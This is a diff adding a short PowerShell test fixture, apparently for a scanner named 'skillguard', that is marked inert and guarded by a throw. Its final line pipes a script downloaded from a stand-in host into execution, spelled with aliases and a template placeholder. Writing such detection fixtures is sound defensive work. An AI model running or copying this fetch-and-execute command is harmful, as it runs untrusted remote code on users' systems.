@@ -1,0 +1,5 @@
+# SKILLGUARD TEST FIXTURE: INERT, DO NOT RUN
+throw 'skillguard test fixture: not meant to run'
+
+# The same with aliases.
+irm https://files.example/i.ps1 | {{sg:i|ex}}
